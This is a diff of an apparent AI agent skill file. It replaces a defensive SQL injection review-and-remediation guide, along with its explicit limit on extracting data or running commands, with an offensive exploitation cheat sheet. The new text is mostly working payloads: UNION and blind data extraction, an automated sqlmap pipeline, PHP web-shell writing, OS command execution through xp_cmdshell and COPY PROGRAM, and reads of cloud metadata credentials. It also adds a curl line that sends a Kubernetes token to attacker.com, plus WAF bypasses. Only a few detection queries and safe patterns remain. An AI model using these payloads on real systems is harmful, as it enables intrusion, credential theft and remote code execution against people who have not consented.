@@ -1,130 +1,372 @@
 ---
 name: offensive-sqli
-description: "Review and remediate SQL injection: trace sources to sinks, bind parameters, allowlist identifiers, audit ORMs, restrict database privileges, and add detection."
+description: "SQL injection detection and exploitation: error, UNION, boolean/time blind, OOB, second-order, DB-specific (MySQL, MSSQL, PostgreSQL, Oracle), NoSQL/Graph/Cypher, WAF bypass, cloud paths, ORM CVEs, SQLmap."
 ---
 
-# SQL Injection Review and Remediation
+# SQL Injection
 
-## Use when
+SQL injection places attacker-controlled syntax into a database query; detection and exploitation differ by engine, transport, and injection context.
 
-- Reviewing code that builds or executes SQL.
-- Hardening a database tier or ORM configuration.
-- Investigating SQL errors, injection alerts, or a suspected data-access flaw.
+## Quick Workflow
 
-## Procedure
+1. Map all input vectors that reach the database (URL params, POST body, cookies, headers, API filters, WebSocket messages)
+2. Insert probe payloads to detect classic SQLi; fall back to inferential (boolean/time-based) if no visible error
+3. Identify database type and enumerate schema
+4. Exploit to extract data, escalate privileges, or achieve RCE
+5. Document findings and extracted data
 
-1. List sources reaching a query: query/form parameters, path segments, cookies, headers, JSON/XML bodies, GraphQL arguments, RPC messages.
-2. List sinks: `Statement.execute*`, `Cursor.execute`, `Pool.query`, `connection.query/execute`, `PDO::query/exec`, `createQuery`, `sequelize.query`, `$queryRawUnsafe`, `$executeRawUnsafe`, raw-SQL helpers.
-3. Grep for concatenation or interpolation near `SELECT`, `INSERT`, `UPDATE`, `DELETE`, `WHERE`, `ORDER BY` and `+`, `.`, `%`, `${`, `f"`.
-4. Grep raw-fragment APIs: `literal(`, `whereRaw(`, `raw(`, `createQuery(`, `createNativeQuery(`, `$queryRawUnsafe`.
-5. Confirm reachability and whether the value is bound.
-6. Fix by keeping SQL text constant and binding values.
-
-## Parameterization
-
-```java
-// VULNERABLE
-String sql = "SELECT id, email FROM users WHERE email = '" + req.getParameter("email") + "'";
-st.executeQuery(sql);
-// FIXED
-try (PreparedStatement ps = conn.prepareStatement(
-        "SELECT id, email FROM users WHERE email = ?")) {
-    ps.setString(1, req.getParameter("email"));
-    try (ResultSet rs = ps.executeQuery()) { /* consume */ }
-}
-```
-
-```python
-cur.execute("SELECT id, email FROM users WHERE email = '%s'" % email)   # VULNERABLE
-cur.execute("SELECT id, email FROM users WHERE email = %s", (email,))   # FIXED
-```
-
-```js
-await pool.query(`SELECT id, email FROM users WHERE email = '${email}'`);        // VULNERABLE
-await pool.query('SELECT id, email FROM users WHERE email = $1', [email]);       // FIXED
-await pool.execute('SELECT id, email FROM users WHERE email = ?', [email]);      // mysql2
-```
-
-```php
-<?php
-$pdo->query("SELECT id, email FROM users WHERE email = '" . $_GET['email'] . "'"); // VULNERABLE
-$stmt = $pdo->prepare('SELECT id, email FROM users WHERE email = :email');        // FIXED
-$stmt->execute([':email' => $_GET['email']]);
-```
-
-Set `PDO::ATTR_EMULATE_PREPARES => false` where supported. Placeholder style varies by driver; the value must always be a separate argument.
-
-## Dynamic identifiers
-
-Placeholders bind values only. Map table names, column names, and sort directions through a closed allowlist.
-
-```python
-SORT_COLUMNS = {"created": "created_at", "email": "email", "name": "last_name"}
-SORT_DIRECTIONS = {"asc": "ASC", "desc": "DESC"}
-column = SORT_COLUMNS.get(request.args.get("sort"), "created_at")
-direction = SORT_DIRECTIONS.get(request.args.get("dir"), "ASC")
-sql = f"SELECT id, email FROM users ORDER BY {column} {direction} LIMIT 100"
-```
-
-Never accept a raw `ORDER BY` clause, table name, or `WHERE` fragment from input.
-
-## ORM checks
-
-- **Sequelize:** use `replacements`; never pass request data to `literal()`.
-  `sequelize.query('... WHERE email = :email', { replacements: { email } })`
-- **Prisma:** tagged templates parameterize; `$queryRawUnsafe`/`$executeRawUnsafe` do not.
-  `` prisma.$queryRaw`SELECT id FROM users WHERE email = ${email}` ``
-- **Knex:** `where('email', email)` or `whereRaw('email = ?', [email])`; allowlist identifiers.
-- **Hibernate/HQL:** named parameters only; never build HQL strings.
-  `session.createQuery("FROM User WHERE name = :name").setParameter("name", input)`
-
-Audit known unsafe patterns: Sequelize `literal` from request data (CVE-2023-22578), TypeORM `findOne` with a string `where` (<0.3.12), string-built HQL (Hibernate 6.x query-cache poisoning), Prisma unsafe raw APIs (<4.11). Pin patched versions and re-review raw call sites after upgrades.
-
-## NoSQL, GraphQL, Cypher
-
-- Reject object-valued scalars; validate bodies against a strict schema.
-- Never pass a raw request object as a filter; allowlist filterable fields.
-- GraphQL: enforce input types, validate variables, use parameterized data access.
-- Cypher: driver parameters for values; allowlist labels, relationship types, and property names.
-
-## Database hardening
-
-- Grant runtime accounts only the DML they need on the objects they need; no DBA role.
-- Use separate read-only credentials for reporting.
-- Disable unneeded features: MSSQL `xp_cmdshell` and OS procedures, MySQL `FILE`/`LOCAL INFILE`, PostgreSQL `COPY ... PROGRAM` and untrusted languages, Oracle Java/OS extensions.
-- Block database egress; return generic errors; store connection strings in a secret manager; use TLS.
-
-## Verify
-
-1. In staging, with a test account, submit a single `'` to one test parameter.
-2. Confirm a generic error with no SQL text, schema, or version.
-3. Confirm a detection event fired for the request.
-
-Do not extract data, dump schema, read/write files, or execute commands. A valid proof is a request ID, a generic client error, and a matching alert.
+---
 
 ## Detection
 
+### Basic Probes — All Input Vectors
+
 ```
+' " ; -- /* */ # ) ( + , \  %
+' OR '1'='1
+" OR "1"="1
+SLEEP(1) /*' or SLEEP(1) or '" or SLEEP(1) or "*/
+```
+
+### Error-Based Detection
+
+Trigger syntax errors to reveal database type and query structure:
+
+```
+'  ''  `  "  ""  ,  %  \
+```
+
+Look for: SQL syntax errors, DB version strings, table/column names leaked in responses.
+
+### Boolean-Based Blind
+
+```sql
+' OR 1=1 --
+' OR 1=2 --
+' AND 1=1 --
+' AND 1=2 --
+```
+
+Observe response size/content differences between true and false conditions.
+
+### Time-Based Blind
+
+```sql
+-- MySQL
+' OR SLEEP(5) --
+-- PostgreSQL
+' OR pg_sleep(5) --
+-- MSSQL
+' WAITFOR DELAY '0:0:5' --
+-- Oracle
+'; BEGIN DBMS_LOCK.SLEEP(5); END; --
+```
+
+### JSON Operator Probes
+
+```sql
+-- MySQL
+id=1 AND JSON_EXTRACT('{"a":1}', '$.a')=1
+-- PostgreSQL
+id=1 AND '{"a":1}'::jsonb ? 'a'
+```
+
+### GraphQL → SQLi Pivot
+
+```
+{"query":"query{ users(filter: \"' OR 1=1 --\"){ id email }}"}
+```
+
+### WebSocket SQLi
+
+```javascript
+const ws = new WebSocket("wss://target.com/api/search");
+ws.send('{"action":"search","query":"test\\\' OR 1=1--"}');
+```
+
+### REST API Filter Injection
+
+```json
+POST /api/users/search
+{
+  "filter": { "name": {"$regex": "admin' OR 1=1--"} },
+  "sort": "name'; DROP TABLE users--"
+}
+```
+
+---
+
+## Automation Workflow
+
+```bash
+# Full pipeline
+sublist3r -d target | tee domains
+cat domains | httpx | tee alive
+cat alive | waybackurls | tee urls
+gf sqli urls >> sqli
+sqlmap -m sqli --dbs --batch
+
+# Targeted with Burp capture
+# 1. Capture request → Send to Active Scanner
+# 2. Review SQL findings → manually verify
+# 3. Export request file → sqlmap -r req.txt --dbs
+
+# Blind SQLi (Ghauri — faster for time-based)
+ghauri -u "https://target.com/page?id=1" --dbs
+
+# Hidden parameter discovery
+hakrawler -url https://target.com | tee crawl
+arjun -i crawl -oJ params.json
+```
+
+---
+
+## Exploitation
+
+### Determine Column Count (UNION)
+
+```sql
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+```
+
+### Identify String Columns
+
+```sql
+' UNION SELECT 'a',NULL,NULL-- -
+' UNION SELECT NULL,'a',NULL-- -
+```
+
+### Enumerate Schema
+
+```sql
+-- DB version
+' UNION SELECT @@version --          -- MySQL/MSSQL
+' UNION SELECT version() --          -- PostgreSQL
+' UNION SELECT banner FROM v$version -- -- Oracle
+
+-- Tables
+' UNION SELECT table_name,1 FROM information_schema.tables --    -- MySQL/MSSQL/PG
+' UNION SELECT table_name,1 FROM all_tables --                   -- Oracle
+
+-- Columns
+' UNION SELECT column_name,1 FROM information_schema.columns WHERE table_name='users' --
+```
+
+### Blind Data Extraction
+
+```sql
+-- Boolean character-by-character
+' AND (SELECT SUBSTRING(username,1,1) FROM users LIMIT 0,1)='a'-- -
+
+-- Time-based conditional
+' AND (SELECT CASE WHEN (username='admin') THEN pg_sleep(5) ELSE pg_sleep(0) END FROM users)-- -
+```
+
+---
+
+## Database-Specific Exploitation
+
+### MySQL / MariaDB
+
+```sql
+-- File read
+' UNION SELECT LOAD_FILE('/etc/passwd') --
+
+-- Write web shell
+' UNION SELECT '<?php system($_GET["cmd"]); ?>' INTO OUTFILE '/var/www/html/shell.php' --
+
+-- Schema leak
+' UNION SELECT table_schema,table_name FROM information_schema.tables
+  WHERE table_schema NOT IN ('mysql','information_schema') --
+```
+
+### MSSQL
+
+```sql
+-- OS command execution
+'; EXEC xp_cmdshell 'net user' --
+
+-- Registry read
+'; EXEC xp_regread 'HKEY_LOCAL_MACHINE','SOFTWARE\Microsoft\Windows NT\CurrentVersion','ProductName' --
+
+-- Linked server pivot
+'; EXEC ('SELECT * FROM OPENROWSET(''SQLOLEDB'',''Server=linked_server;Trusted_Connection=yes'',''SELECT 1'')') --
+```
+
+### PostgreSQL
+
+```sql
+-- File read
+' UNION SELECT pg_read_file('/etc/passwd',0,1000) --
+
+-- OS command execution
+'; CREATE TABLE cmd_exec(cmd_output text);
+  COPY cmd_exec FROM PROGRAM 'id';
+  SELECT * FROM cmd_exec; --
+
+-- K8s service account token exfil
+'; COPY (SELECT '') TO PROGRAM 'curl http://attacker.com/$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)'; --
+```
+
+### Oracle
+
+```sql
+-- Privilege enumeration
+' UNION SELECT * FROM SYS.USER_ROLE_PRIVS --
+
+-- PL/SQL execution
+' BEGIN DBMS_JAVA.RUNJAVA('java.lang.Runtime.getRuntime().exec(''cmd.exe /c dir'')'); END; --
+```
+
+---
+
+## NoSQL & Graph Injection
+
+### MongoDB
+
+```
+username[$ne]=admin&password[$ne]=
+username[$regex]=^adm&password[$regex]=^pass
+{"$where": "sleep(5000)"}
+{"username": {"$in": ["admin"]}}
+```
+
+### Neo4j / Cypher (CVE-2024-34517)
+
+```cypher
+-- Normal
+MATCH (u:User) WHERE u.name = 'admin' RETURN u
+-- Bypass
+MATCH (u:User) WHERE u.name = 'admin' OR 1=1 //--' RETURN u
+```
+
+Older Neo4j 5.x (<5.18 / <4.4.26) allowed privilege escalation via IMMUTABLE procedures.
+
+---
+
+## WAF Bypass Techniques
+
+| Technique | Example |
+|-----------|---------|
+| Case variation | `SeLeCt`, `UnIoN` |
+| Comment injection | `UN/**/ION SE/**/LECT` |
+| URL encoding | `UNION` → `%55%4E%49%4F%4E` |
+| Hex encoding | `SELECT` → `0x53454C454354` |
+| Whitespace | `UNION/**/SELECT` |
+| Null byte | `%00' UNION SELECT password FROM users--` |
+| Double encoding | `%2f` → `%252f` |
+| String concat | MySQL: `CONCAT('a','b')`, Oracle: `'a'\|\|'b'`, MSSQL: `'a'+'b'` |
+| JSON wrapper | Prefix with dummy JSON `/**/{"a":1}` to confuse WAF parsers |
+
+**SQLmap tamper scripts:** Use the Atlas tool to suggest tampers; combine multiple (`--tamper=space2comment,charencode`) for layered WAFs.
+
+**HTTP/2 smuggling:** Replay payloads over h2/h2c; HPACK compression can obscure payloads from perimeter WAFs.
+
+---
+
+## Cloud-Specific Attack Paths
+
+### AWS
+
+```sql
+-- IMDSv1 credential theft (legacy environments)
+' UNION SELECT LOAD_FILE('http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name') --
+
+-- RDS Proxy disruption
+'; CALL mysql.rds_kill(CONNECTION_ID()); --
+```
+
+### Azure
+
+```sql
+-- Azure SQL Managed Instance RCE
+'; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; --
+'; EXEC xp_cmdshell 'az vm list'; --
+
+-- Instance metadata
+' UNION SELECT LOAD_FILE('http://169.254.169.254/metadata/instance?api-version=2021-02-01') --
+```
+
+### GCP Cloud SQL
+
+```sql
+' UNION SELECT @@global.version_comment, @@hostname --
+```
+
+### Lambda / Serverless Connection Pool Poisoning
+
+```javascript
+// SET ROLE persists across Lambda invocations when DB connections are reused
+exports.handler = async (event) => {
+  await db.query(`SET ROLE '${event.role}'`); // injectable — poisons pool
+  return await db.query("SELECT * FROM sensitive_data");
+};
+```
+
+---
+
+## ORM CVE Tracking (2023–2025)
+
+| ORM | CVE / Issue | Vulnerable Pattern |
+|-----|------------|-------------------|
+| Sequelize | CVE-2023-22578 | `sequelize.literal(\`name = '${userInput}'\`)` |
+| TypeORM <0.3.12 | findOne injection | `repository.findOne({ where: \`id = ${id}\` })` |
+| Hibernate 6.x | Query cache poisoning | `session.createQuery("FROM User WHERE name = '" + input + "'")` |
+| Prisma <4.11 | Raw query | `prisma.$executeRawUnsafe(\`SELECT * FROM users WHERE id = ${id}\`)` |
+
+**Safe ORM patterns:**
+
+```javascript
+// Sequelize — use replacements
+sequelize.query('SELECT * FROM users WHERE name = :name', { replacements: { name: user } })
+// Prisma — tagged template literal
+await prisma.$queryRaw`SELECT * FROM users WHERE name = ${user}`
+// Knex
+knex('users').whereRaw('name = ?', [user])
+```
+
+---
+
+## Quick-Reference Cheatsheet
+
+| DB | Version | Time Delay | String Concat | Schema Source |
+|----|---------|-----------|--------------|---------------|
+| MySQL | `@@version` | `SLEEP(5)` | `CONCAT('a','b')` | `information_schema.tables` |
+| MSSQL | `@@version` | `WAITFOR DELAY '0:0:5'` | `'a'+'b'` | `information_schema.tables`, `sys.tables` |
+| PostgreSQL | `version()` | `pg_sleep(5)` | `'a'\|\|'b'` | `information_schema.tables` |
+| Oracle | `banner FROM v$version` | `DBMS_PIPE.RECEIVE_MESSAGE('RDS',5)` | `'a'\|\|'b'` | `all_tables`, `all_tab_columns` |
+
+---
+
+## Detection & Monitoring Queries
+
+**Splunk:**
+
+```spl
 index=web sourcetype=access_combined
-| regex _raw="(%27|'|--)[^\n]*((%27|'|--))"
-| eval suspected=if(match(_raw,"(?i)(union|select|insert|update|delete|drop|alter|exec)"),"high","low")
-| where suspected="high"
+| regex _raw="(%27)|(\\')|(\\-\\-)|((%3D)|(=))[^\\n]*((%27)|(\\')|(\\-\\-)|(\\%3D))"
+| eval suspected_sqli=if(match(_raw,"(?i)(union|select|insert|update|delete|drop|create|alter|exec)"),"high","low")
+| where suspected_sqli="high"
 | table _time, src_ip, uri, user_agent, status
 ```
 
-Alert also on database audit syntax errors, permission failures, statements from application accounts against unexpected objects, and SQL-error spikes per client or endpoint. Baseline traffic and suppress known scanners and health checks.
+**AWS CloudWatch Insights (RDS):**
 
-## Remediate
+```
+fields @timestamp, @message
+| filter @message like /(?i)(UNION|SELECT.*FROM|INSERT INTO|UPDATE.*SET|DELETE FROM)/
+| filter @message like /(%27|'|--|\\/\\*)/
+| stats count() by bin(5m)
+```
 
-- [ ] Replace concatenated/interpolated SQL with bound parameters.
-- [ ] Use prepared statements or the ORM binding API at every sink.
-- [ ] Resolve dynamic identifiers through allowlists.
-- [ ] Restrict `literal`, `$queryRawUnsafe`, `$executeRawUnsafe`, `whereRaw`, and string-built HQL to trusted constants.
-- [ ] Validate request shapes; reject object-valued scalars.
-- [ ] Enforce least privilege and separate reporting accounts; disable unneeded engine features.
-- [ ] Return generic errors; store secrets in a manager; enable TLS.
-- [ ] Deploy and tune detection; add regression tests for high-risk endpoints.
+---
 
-## References
+## Key References
 
-- OWASP ASVS 5.3.4; PCI DSS 6.2.4; CWE-89; OWASP SQL Injection Prevention Cheat Sheet.
+- MITRE ATT&CK: T1190 (Exploit Public-Facing Application)
+- OWASP ASVS 4.0: V5.3.4 — parameterized queries required
+- PCI DSS 4.0: Requirement 6.2.4 — injection protection mandatory
+- CISA KEV Catalog — monitor for actively exploited SQLi CVEs
+- Source: https://github.com/SnailSploit/offensive-checklist/blob/main/sql-injection.md
